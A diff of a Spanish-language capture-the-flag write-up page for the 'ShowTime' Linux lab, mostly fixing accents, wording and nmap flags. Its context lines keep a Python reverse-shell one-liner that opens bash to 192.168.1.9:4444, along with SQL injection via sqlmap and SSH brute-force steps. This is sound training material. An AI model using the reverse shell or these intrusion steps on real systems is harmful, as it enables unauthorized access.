@@ -33,14 +33,14 @@
 
     <main class="max-w-4xl mx-auto px-6 py-12">
 
-    <h1 class="text-4xl font-bold mb-2">🔹Maquina: ShowTime</h1>
+    <h1 class="text-4xl font-bold mb-2">🔹Máquina: ShowTime</h1>
     <p class="text-gray-400 text-sm mb-8">📅 Publicado el 14/08/2025 | Categoría: LINUX </p>
 
     <section class="mb-8">
         <h2 class="text-2xl font-semibold mb-2">📝 Descripción</h2>
         <p class="text-gray-300 leading-relaxed">
             Este reto consiste en comprometer una máquina Linux en un entorno controlado. No se proporciona una flag directa,
-            pero el objetivo es obtener acceso privilegiado (root) y entender el vector de escalada a través de un script de backup vulnerable.
+            pero el objetivo es obtener acceso privilegiado (root) y entender el vector de escalada, que en este caso encadena permisos sudo inseguros entre usuarios (joe → luciano → root).
         </p>
     </section>
 
@@ -52,7 +52,7 @@
             Una vez dentro del sistema como usuario limitado, buscamos posibles vectores de escalada de privilegios.
         </p>
         <pre><code class="language-bash">
-            sudo nmap -p- -open -O -sS -sC -min-rate 5000 -n -Pn 172.17.0.2
+            sudo nmap -p- --open -O -sS -sC --min-rate 5000 -n -Pn 172.17.0.2
             
                 PORT   STATE SERVICE
                 22/tcp open  ssh
@@ -64,8 +64,8 @@
         </code></pre>
 
         <p class="text-gray-300 mt-4">
-            en el http encontramos http://172.17.0.2/login_page/ el cual tiene la vulnerabilidad de inyeccion de sql, 
-            al saber esto capture la peticion con burp suit y la guarde en log.txt para luego usarla con sqlmap.
+            En el HTTP encontramos http://172.17.0.2/login_page/, que es vulnerable a inyección SQL. 
+            Sabiendo esto, capturé la petición con Burp Suite y la guardé en log.txt para luego usarla con sqlmap.
         </p>
 
         <pre><code class="language-bash">
@@ -124,22 +124,23 @@
         </code></pre>
 
         <p class="text-gray-300 mt-4">
-            Entramos como joe, ahora tenemos acceso a /admin-panel.php donde se pueden ejecutar comandos en python.
+            Entramos como joe, ahora tenemos acceso a /admin-panel.php donde se pueden ejecutar comandos en Python.
         </p>
 
         <p class="text-gray-300 mb-4">
-            puduen hacer eso creamos una reverse shell
+            Aprovechando eso, creamos una reverse shell
         </p>
 
         <pre><code class="language-bash">
             __import__('os').system("bash -c 'bash -i >& /dev/tcp/192.168.1.9/4444 0>&1'")
         </code></pre>
 
+    </section>
     <!-- Explotación / Resolución -->
     <section class="mb-8">
         <h2 class="text-2xl font-semibold mb-2">💣 Escalada de privilegios / Resolución</h2>
         <p class="text-gray-300 mb-4">
-            En tmp encontre un archivo que parecia que contenia contraseñas(.hidden_text.txt):
+            En /tmp encontré un archivo que parecía contener contraseñas (.hidden_text.txt):
         </p>
 
         <pre><code class="language-bash">
@@ -154,7 +155,7 @@
         </code></pre>
 
         <p class="text-gray-300 mt-4">
-            Lo  descargue usando python situado en la maquina victima:
+            Lo descargué levantando un servidor con Python en la máquina víctima:
         </p>
 
         <pre><code class="language-bash">
@@ -162,7 +163,7 @@
         </code></pre>
 
         <p class="text-gray-300 mt-4">
-            Situado en la maquina atacante:
+            Desde la máquina atacante:
         </p>
 
         <pre><code class="language-bash">
@@ -170,7 +171,7 @@
         </code></pre>
 
         <p class="text-gray-300 mt-4">
-            Convertimos las mayusculas en minusculas
+            Convertimos las mayúsculas en minúsculas:
         </p>
 
         <pre><code class="language-bash">
@@ -178,7 +179,7 @@
         </code></pre>
 
         <p class="text-gray-300 mt-4">
-            hacemos fueza bruta en ssh:
+            Hacemos fuerza bruta en SSH:
         </p>
 
         <pre><code class="language-bash">
@@ -203,7 +204,7 @@
         </code></pre>
 
         <p class="text-gray-300 mt-4">
-            Volvemos a hace un sudo -l:
+            Volvemos a hacer un sudo -l:
         </p>
 
         <pre><code class="language-bash">
@@ -217,7 +218,7 @@
 
         <p class="text-gray-300 mt-4">
             Nos movemos a /home/luciano/ para modificar script.sh 
-            y lo modificamos con echo porque no tiene ningun editor:
+            y lo modificamos con echo porque no hay ningún editor:
         </p>
 
         <pre><code class="language-bash">
